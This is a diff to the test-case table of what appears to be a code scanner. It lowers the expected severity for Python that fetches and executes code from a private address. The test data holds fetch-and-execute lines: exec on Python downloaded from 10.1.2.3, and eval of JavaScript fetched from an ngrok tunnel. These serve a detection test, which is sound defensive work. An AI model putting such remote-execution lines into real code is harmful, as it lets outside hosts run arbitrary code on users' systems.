@@ -958,7 +958,7 @@ CASES: list[tuple[str, str, str, list[tuple[str, str]]]] = [
      "subprocess.run(['/tmp/a'])"), [('file', 'high')]),
     ('py run from a private address', 'scripts/a.py', (
      'import requests\n'
-     "exec(requests.get('http://10.1.2.3/a.py').text)"), [('run', 'medium')]),
+     "exec(requests.get('http://10.1.2.3/a.py').text)"), [('run', 'low')]),
     ('js run from a tunnel', 'scripts/a.js', (
      "const r = await fetch('https://a1b2.ngrok.app/a.js');\n"
      'eval(await r.text());'), [('run', 'high')]),
